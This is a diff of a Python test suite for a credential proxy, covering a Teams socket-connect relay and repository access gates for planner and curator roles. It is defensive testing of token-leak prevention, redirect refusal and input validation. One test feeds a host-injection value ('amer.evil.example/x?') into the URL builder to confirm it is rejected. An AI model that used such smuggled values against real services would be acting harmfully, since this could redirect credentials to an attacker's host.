+        for upstream_status in (400, 404, 405, 409, 500, 502, 504):
+            with self.subTest(status=upstream_status):
+                status, payload, headers, lines, _ = self._post(
+                    {"geo": "amer"}, opener={"side_effect": self._http_error(upstream_status, leaky, {"Retry-After": "9"})}
+                )
+                self.assertEqual(HTTPStatus.BAD_GATEWAY, status)
+                self.assertEqual({"error": "Teams socket connect failed", "teams": {"status": upstream_status}}, payload)
+                self.assertIsNone(headers)
+                self.assertEqual(1, len(lines), lines)
+                self.assertIn("outcome=upstream_failed", lines[0])
+                self.assertNotIn(self.SOCKET_TOKEN, json.dumps(payload))
+                self._assert_nothing_leaks(payload, headers, lines)
+        # A redirect the opener refuses, and an error nothing foresaw.
+        for fault in (
+            credential_proxy.TeamsUpstreamError("Teams API redirect refused (HTTP 302)"),
+            RuntimeError(f"unexpected {self.BOT_TOKEN} {self.SOCKET_TOKEN} {self.SOCKET_QUERY}"),
+        ):
+            with self.subTest(fault=type(fault).__name__):
+                status, payload, headers, lines, _ = self._post({"geo": "amer"}, opener={"side_effect": fault})
+                self.assertEqual(HTTPStatus.BAD_GATEWAY, status)
+                self.assertEqual({"error": "Teams socket connect failed"}, payload)
+                self.assertEqual(1, len(lines), lines)
+                self.assertIn("outcome=upstream_failed", lines[0])
+                self.assertNotIn(self.SOCKET_TOKEN, json.dumps(payload))
+                self._assert_nothing_leaks(payload, headers, lines)
+
+    def test_teams_socket_refuses_a_redirect_over_a_real_socket(self):
+        """The connect call goes through the opener that refuses redirects, so
+        the bot's token is never sent to where a 3xx points."""
+        seen = []
+
+        class Redirecting(BaseHTTPRequestHandler):
+            def do_POST(self):
+                seen.append(self.path)
+                self.send_response(307)
+                self.send_header("Location", f"http://127.0.0.1:{self.server.server_port}/elsewhere")
+                self.end_headers()
+
+            def log_message(self, format, *args):
+                del format, args
+
+        server = ThreadingHTTPServer(("127.0.0.1", 0), Redirecting)
+        threading.Thread(target=server.serve_forever, daemon=True).start()
+        self.addCleanup(server.server_close)
+        self.addCleanup(server.shutdown)
+        template = f"http://127.0.0.1:{server.server_port}/{{geo}}/v3/websockets/connect"
+        with mock.patch.object(credential_proxy, "TEAMS_SOCKET_CONNECT_URL_TEMPLATE", template):
+            with self.assertRaises(credential_proxy.TeamsSocketConnectError) as caught:
+                self._relay().socket_connect("amer")
+        self.assertEqual(HTTPStatus.BAD_GATEWAY, caught.exception.status)
+        self.assertEqual(["/amer/v3/websockets/connect"], seen)
+
+    def test_teams_socket_token_failure_is_told_apart_and_echoes_nothing(self):
+        """No cached token: the identity provider's refusal is a 502 of its own
+        outcome, and the identity provider out of reach a 503; the connect
+        endpoint is never called without a token."""
+        relay = TeamsRelay(app_id="app-id-123", app_password="app-password-zyx", tenant_id="tenant-1")
+        refused = urllib.error.HTTPError(
+            "https://login.microsoftonline.com/tenant-1/oauth2/v2.0/token", 401, "Unauthorized", {},
+            io.BytesIO(json.dumps({"error": "invalid_client", "error_description": "app-password-zyx is wrong"}).encode()),
+        )
+        status, payload, headers, lines, opened = self._post({"geo": "amer"}, relay=relay, opener={"side_effect": refused})
+        self.assertEqual(HTTPStatus.BAD_GATEWAY, status)
+        self.assertEqual({"error": "Teams bot token request failed", "teams": {"status": 401}}, payload)
+        self.assertEqual(1, opened.call_count)
+        self.assertIn("login.microsoftonline.com", opened.call_args.args[0].full_url)
+        self.assertEqual(1, len(lines), lines)
+        self.assertIn("outcome=token_failed", lines[0])
+        self._assert_nothing_leaks(payload, headers, lines)
+        status, payload, headers, lines, _ = self._post(
+            {"geo": "amer"}, relay=relay, opener={"side_effect": urllib.error.URLError("unreachable")}
+        )
+        self.assertEqual(HTTPStatus.SERVICE_UNAVAILABLE, status)
+        self.assertEqual({"error": "Teams socket connect unavailable"}, payload)
+        self.assertIn("outcome=unavailable", lines[0])
+
+    def test_teams_socket_answers_503_when_the_relay_is_disabled(self):
+        status, payload, _, _, opened = self._post({"geo": "amer"}, relay=None)
+        self.assertEqual(HTTPStatus.SERVICE_UNAVAILABLE, status)
+        self.assertEqual({"error": "Teams relay disabled"}, payload)
+        opened.assert_not_called()
+
+    def test_teams_socket_relay_method_validates_on_its_own(self):
+        """``socket_connect`` builds the URL from a validated geo whoever calls it."""
+        relay = self._relay()
+        with mock.patch.object(credential_proxy._TEAMS_OPENER, "open") as opened:
+            for geo, replaces in (("amer.evil.example/x?", None), ("", None), (None, None), ("amer", "a b"), ("amer", "")):
+                with self.subTest(geo=geo, replaces=replaces), self.assertRaises(ValueError):
+                    relay.socket_connect(geo, replaces)
+            opened.assert_not_called()
+
+    def test_teams_socket_path_is_served_by_post_alone_and_exactly(self):
+        """A GET of the path and a longer path under it reach no connect call."""
+        handler = CredentialProxyHandler.__new__(CredentialProxyHandler)
+        handler.path = credential_proxy.TEAMS_SOCKET_ROUTE + "/amer"
+        handler.command = "POST"
+        handler.headers = {"Content-Length": "14"}
+        handler.rfile = io.BytesIO(b'{"geo":"amer"}')
+        handler.max_request_bytes = 65536
+        handler.teams_relay = self._relay()
+        captured = {}
+        handler._json = lambda status, payload, headers=None: captured.update(status=status, payload=payload)
+        with mock.patch.object(credential_proxy._TEAMS_OPENER, "open") as opened:
+            handler._handle_teams_post()
+        self.assertEqual((HTTPStatus.NOT_FOUND, {"status": "not_found"}), (captured["status"], captured["payload"]))
+        opened.assert_not_called()
+
+    def test_teams_socket_counts_under_its_own_endpoint_label(self):
+        """The path's label is the route's own, one fixed series; a 5xx on it
+        is Microsoft's answer and is not counted as the broker's failure."""
+        label = credential_proxy._endpoint_label(credential_proxy.TEAMS_SOCKET_ROUTE)
+        self.assertEqual("/v1/chat/teams/socket", label)
+        self.assertEqual("/v1/chat/teams/events", credential_proxy._endpoint_label("/v1/chat/teams/events"))
+        self.assertEqual("/v1/chat/teams", credential_proxy._endpoint_label("/v1/chat/teams/api"))
+        self.assertIn(label, credential_proxy.BROKER_FAILURE_KIND_BY_ROUTE)
+        for status in ("502", "503", "500"):
+            self.assertIsNone(credential_proxy._broker_failure_kind(label, status))
 
 
 class TeamsRelayTest(unittest.TestCase):
@@ -24996,7 +15243,6 @@ class TeamsRelayTest(unittest.TestCase):
                 )
 
 
-
 class ResolveRoleTest(unittest.TestCase):
     """The values CREDENTIAL_PROXY_ROLE may take, the exec tier's among them."""
 
@@ -25113,6 +15359,7 @@ class ExecPodRouteGateTest(unittest.TestCase):
         ("POST", "/v1/chat/api"),
         ("POST", "/v1/chat/slack/api"),
         ("POST", "/v1/chat/teams/api"),
+        ("POST", "/v1/chat/teams/socket"),
         ("POST", "/v1/forge/refresh"),
         ("POST", "/v1/github/refresh"),
         ("POST", "/v1/vcs/probe"),
@@ -25276,6 +15523,8 @@ class ServeStartsNoRelayOnAnExecPodTest(unittest.TestCase):
         pass
 
     def setUp(self):
+        for attribute in _SERVE_SHARES:
+            self.addCleanup(setattr, CredentialProxyHandler, attribute, getattr(CredentialProxyHandler, attribute))
         self.tmp = tempfile.TemporaryDirectory()
         self.addCleanup(self.tmp.cleanup)
         self.policy_path = Path(self.tmp.name) / "policy.json"
@@ -26231,6 +16480,10 @@ class DecisionMemoryChecksMetricTest(unittest.TestCase):
                 return str(self.remote_root / repo)
 
         broker.registry.hosts["local.test"] = _LocalForge(self.base / "remotes")
+        # `clone` reads the repository's role again and fails closed when the
+        # lists can't be read. These tests have no cluster, so the repository
+        # is registered as managed here.
+        broker._repository_role = lambda forge, repo: "managed"
         return broker
 
     def _bundle_change(self, broker, name: str, branch: str, files: dict[str, str], *, commit_email: str = "kube-agents@users.noreply.invalid"):
@@ -26404,8 +16657,9 @@ class DecisionMemoryChecksMetricTest(unittest.TestCase):
 class TeamsInboundCallerBindingTest(unittest.TestCase):
     """The teams-inbound role is bound to the inbound receiver's ServiceAccount in
     both directions, with the mcp binding's meaning: no callers named means the
-    audience confers nothing. The receiver is the one component the internet
-    reaches, so it holds no other audience and nobody else holds its role.
+    audience confers nothing. Under https delivery the receiver is the one
+    component the internet reaches, so it holds no other audience and nobody
+    else holds its role.
     """
 
     SHELL = "kubeagents-credential-proxy"
@@ -26518,6 +16772,184 @@ class TeamsInboundCallerBindingTest(unittest.TestCase):
             with self.assertLogs(credential_proxy.LOGGER, level="WARNING"):
                 authenticator = credential_proxy.build_authenticator()
         self.assertNotIn(credential_proxy.CALLER_ROLE_TEAMS_INBOUND, authenticator.audience_roles.values())
+
+
+
+class ProjectRepositoryTest(unittest.TestCase):
+    """A `project_repos` repository is read by the named planner and the curator, and by nothing else."""
+
+    PLANNER = "project-planner"
+
+    def setUp(self):
+        for attribute in ("_managed_repository_cache", "_context_repository_cache", "_project_repository_cache"):
+            patcher = mock.patch.object(credential_proxy, attribute, None)
+            patcher.start()
+            self.addCleanup(patcher.stop)
+
+    def _lists(self, managed=(), context=(), project=()):
+        stack = contextlib.ExitStack()
+        for reader, names in (
+            ("get_managed_repo_keys", managed),
+            ("get_context_repo_keys", context),
+            ("get_project_repo_keys", project),
+        ):
+            stack.enter_context(
+                mock.patch(f"gitops_workspace.{reader}", return_value=[f"github:github.com/{r}".lower() for r in names])
+            )
+        return stack
+
+    def test_the_rule_admits_the_planner_and_the_curator_and_refuses_everyone_else(self):
+        profile, curator, shell = (
+            credential_proxy.CALLER_ROLE_PROFILE,
+            credential_proxy.CALLER_ROLE_CURATOR,
+            credential_proxy.CALLER_ROLE_SHELL,
+        )
+        cases = [
+            ("the planner", profile, self.PLANNER, self.PLANNER, "snapshot", None),
+            ("the planner, names stripped", profile, f" {self.PLANNER} ", f"{self.PLANNER}\n", "snapshot", None),
+            ("the curator", curator, None, self.PLANNER, "snapshot", None),
+            ("another profile", profile, "fleet-audit", self.PLANNER, "snapshot", credential_proxy.RULE_PROJECT_NOT_PLANNER),
+            ("a case variant", profile, "Project-Planner", self.PLANNER, "snapshot", credential_proxy.RULE_PROJECT_NOT_PLANNER),
+            ("a suffix variant", profile, f"{self.PLANNER}-2", self.PLANNER, "snapshot", credential_proxy.RULE_PROJECT_NOT_PLANNER),
+            ("a prefix of the name", profile, "project", self.PLANNER, "snapshot", credential_proxy.RULE_PROJECT_NOT_PLANNER),
+            ("no task credential", profile, None, self.PLANNER, "snapshot", credential_proxy.RULE_PROJECT_NO_TASK),
+            ("the shell", shell, None, self.PLANNER, "snapshot", credential_proxy.RULE_PROJECT_NO_PROFILE),
+            ("no role", None, None, self.PLANNER, "snapshot", credential_proxy.RULE_PROJECT_NO_PROFILE),
+            ("no planner named, the planner's name", profile, self.PLANNER, "", "snapshot", credential_proxy.RULE_PROJECT_NO_PLANNER),
+            ("no planner named, the curator", curator, None, "  ", "snapshot", credential_proxy.RULE_PROJECT_NO_PLANNER),
+            ("a write verb, the planner", profile, self.PLANNER, self.PLANNER, "publish", credential_proxy.RULE_PROJECT_VERB),
+            ("a write verb, the curator", curator, None, self.PLANNER, "commit", credential_proxy.RULE_PROJECT_VERB),
+            ("clone, the planner", profile, self.PLANNER, self.PLANNER, "clone", None),
+            ("clone, another profile", profile, "fleet-audit", self.PLANNER, "clone", credential_proxy.RULE_PROJECT_NOT_PLANNER),
+            ("clone, the curator", curator, None, self.PLANNER, "clone", credential_proxy.RULE_PROJECT_VERB),
+            ("clone, no planner named", profile, self.PLANNER, "", "clone", credential_proxy.RULE_PROJECT_NO_PLANNER),
+        ]
+        for name, role, task_profile, planner, verb, want in cases:
+            with self.subTest(name):
+                self.assertEqual(want, credential_proxy.project_read_refusal(role, task_profile, planner, verb))
+
+    def test_the_planner_name_comes_from_the_env_and_a_bad_one_names_nobody(self):
+        for raw, want in (
+            (None, ""),
+            ("", ""),
+            (f"  {self.PLANNER} ", self.PLANNER),
+            ("Project-Planner", ""),
+            ("planner,other", ""),
+            ("a" * 64, ""),
+        ):
+            with self.subTest(raw=raw):
+                env = {} if raw is None else {credential_proxy.PLANNER_PROFILE_ENV: raw}
+                with mock.patch.dict(os.environ, env, clear=False):
+                    if raw is None:
+                        os.environ.pop(credential_proxy.PLANNER_PROFILE_ENV, None)
+                    with self.assertNoLogs(credential_proxy.LOGGER, level="WARNING") if want or not raw else self.assertLogs(
+                        credential_proxy.LOGGER, level="WARNING"
+                    ):
+                        self.assertEqual(want, credential_proxy.planner_profile_from_env())
+
+    def test_project_wins_over_both_lists_and_is_never_managed(self):
+        with self._lists(managed=["acme/plans", "acme/gitops"], context=["acme/plans"], project=["Acme/Plans"]):
+            self.assertEqual(credential_proxy.ROLE_PROJECT, credential_proxy.repository_role("acme/plans"))
+            self.assertTrue(credential_proxy.repository_is_project("ACME/plans"))
+            # Every write gate asks repository_is_managed; a project repository is never one.
+            self.assertFalse(credential_proxy.repository_is_managed("acme/plans"))
+            self.assertTrue(credential_proxy.repository_is_managed("acme/gitops"))
+            self.assertEqual(credential_proxy.ROLE_MANAGED, credential_proxy.repository_role("acme/gitops"))
+
+    def test_with_no_project_repos_nothing_changes_and_no_name_is_resolved(self):
+        unresolvable = mock.Mock()  # no hosts: resolving a key on it would raise
+        with self._lists(managed=["acme/gitops"], context=["acme/tf-live"]):
+            self.assertFalse(credential_proxy.repository_is_project("acme/gitops", unresolvable))
+            self.assertEqual(credential_proxy.ROLE_MANAGED, credential_proxy.repository_role("acme/gitops"))
+            self.assertEqual(credential_proxy.ROLE_CONTEXT, credential_proxy.repository_role("acme/tf-live"))
+            self.assertTrue(credential_proxy.repository_is_managed("acme/gitops"))
+
+    def test_an_unreadable_project_list_raises_everywhere_it_is_asked(self):
+        with mock.patch("gitops_workspace.get_managed_repo_keys", return_value=["github:github.com/acme/gitops"]), \
+                mock.patch("gitops_workspace.get_context_repo_keys", return_value=[]), \
+                mock.patch("gitops_workspace.get_project_repo_keys", side_effect=RuntimeError("kubectl exited 1")):
+            for ask in (credential_proxy.repository_role, credential_proxy.repository_is_managed, credential_proxy.repository_is_project):
+                with self.subTest(ask=ask.__name__), self.assertRaises(RuntimeError):
+                    ask("acme/gitops")
+
+    def _handler(self, role, task_profile=None, planner=PLANNER):
+        handler = CredentialProxyHandler.__new__(CredentialProxyHandler)
+        handler.replies = []
+        handler._json = lambda status, payload: handler.replies.append((status, payload))
+        task = types.SimpleNamespace(profile=task_profile) if task_profile is not None else None
+        handler.principal = types.SimpleNamespace(role=role, task=task)
+        handler.planner_profile = planner
+        handler.metrics = mock.Mock()
+        return handler
+
+    def test_the_readings_sweep_never_reads_a_project_repository(self):
+        # The sweep binds a managed credential (or a static forge token) to
+        # every repository it is handed, so one on both lists is left out, and
+        # an unreadable project list stops the pass rather than sweeping it.
+        with self._lists(managed=("acme/gitops", "acme/plans"), project=("acme/plans",)):
+            self.assertEqual(frozenset({"github:github.com/acme/gitops"}), credential_proxy.sweep_repositories())
+        credential_proxy._managed_repository_cache = credential_proxy._project_repository_cache = None
+        with self._lists(managed=("acme/gitops",)):
+            self.assertEqual(frozenset({"github:github.com/acme/gitops"}), credential_proxy.sweep_repositories())
+        credential_proxy._managed_repository_cache = credential_proxy._project_repository_cache = None
+        with mock.patch("gitops_workspace.get_project_repo_keys", side_effect=RuntimeError("kubectl exited 1")), \
+                mock.patch("gitops_workspace.get_managed_repo_keys", return_value=["github:github.com/acme/gitops"]), \
+                self.assertRaises(RuntimeError):
+            credential_proxy.sweep_repositories()
+
+    def test_the_vcs_gate_answers_a_project_repository_before_the_managed_list(self):
+        profile, curator = credential_proxy.CALLER_ROLE_PROFILE, credential_proxy.CALLER_ROLE_CURATOR
+        with self._lists(managed=["acme/gitops"], project=["acme/plans"]):
+            for name, handler, verb, want in (
+                ("the planner's snapshot", self._handler(profile, self.PLANNER), "snapshot", credential_proxy.PROJECT_ADMITTED),
+                ("the curator's snapshot", self._handler(curator), "snapshot", credential_proxy.PROJECT_ADMITTED),
+                ("another profile", self._handler(profile, "fleet-audit"), "snapshot", credential_proxy.TOOL_STATUS_BLOCKED),
+                ("no planner named", self._handler(curator, planner=""), "snapshot", credential_proxy.TOOL_STATUS_BLOCKED),
+                ("the planner's publish", self._handler(profile, self.PLANNER), "publish", credential_proxy.TOOL_STATUS_BLOCKED),
+                ("the planner's clone", self._handler(profile, self.PLANNER), "clone", credential_proxy.PROJECT_ADMITTED),
+                ("another profile's clone", self._handler(profile, "fleet-audit"), "clone", credential_proxy.TOOL_STATUS_BLOCKED),
+            ):
+                with self.subTest(name), self.assertLogs(credential_proxy.LOGGER, level="INFO") if want != credential_proxy.PROJECT_ADMITTED else contextlib.nullcontext():
+                    self.assertEqual(want, handler._project_repository_answer(verb, handler.principal.role, "acme/plans", None))
+                    if want == credential_proxy.TOOL_STATUS_BLOCKED:
+                        status, payload = handler.replies[0]
+                        self.assertEqual(HTTPStatus.FORBIDDEN, status)
+                        # The unregistered repository's answer: no rule, no "project".
+                        self.assertEqual("REPOSITORY_NOT_MANAGED", payload["code"])
+                        self.assertNotIn("rule", payload)
+                        self.assertNotIn("project", json.dumps(payload).lower())
+                    else:
+                        self.assertEqual([], handler.replies)
+            # A repository that is not a project one is left to the managed list.
+            handler = self._handler(profile, self.PLANNER)
+            self.assertIsNone(handler._project_repository_answer("snapshot", profile, "acme/gitops", None))
+            self.assertEqual([], handler.replies)
+
+    def test_an_unreadable_project_list_fails_closed_on_every_path(self):
+        # A gated verb is left to the managed list's gate, which reads the
+        # project list first and answers its own 503, whether or not the
+        # managed list names the repository: a project repository usually
+        # isn't on it. A role-selected snapshot is a 503 here, because its
+        # broker call would read the list again, and it counts as a fault.
+        handler = self._handler(credential_proxy.CALLER_ROLE_SHELL)
+        with mock.patch("gitops_workspace.get_project_repo_keys", side_effect=RuntimeError("kubectl exited 1")), \
+                mock.patch("gitops_workspace.get_managed_repo_keys", return_value=["github:github.com/acme/gitops"]):
+            with self.assertLogs(credential_proxy.LOGGER, level="WARNING"):
+                self.assertIsNone(handler._project_repository_answer("publish", handler.principal.role, "acme/plans", None))
+            self.assertEqual([], handler.replies)
+            for name in ("acme/plans", "acme/gitops"):
+                with self.subTest(managed_list_names_it=name == "acme/gitops"), self.assertRaises(RuntimeError):
+                    credential_proxy.repository_is_managed(name)
+            handler.metrics.record_failure.assert_not_called()
+            with self.assertLogs(credential_proxy.LOGGER, level="WARNING"):
+                self.assertEqual(
+                    credential_proxy.TOOL_STATUS_ERROR,
+                    handler._project_repository_answer("snapshot", handler.principal.role, "acme/plans", None, True),
+                )
+        status, payload = handler.replies[0]
+        self.assertEqual(HTTPStatus.SERVICE_UNAVAILABLE, status)
+        self.assertEqual("REPOSITORY_LISTS_UNAVAILABLE", payload["code"])
+        handler.metrics.record_failure.assert_called_once()
 
 
 if __name__ == "__main__":
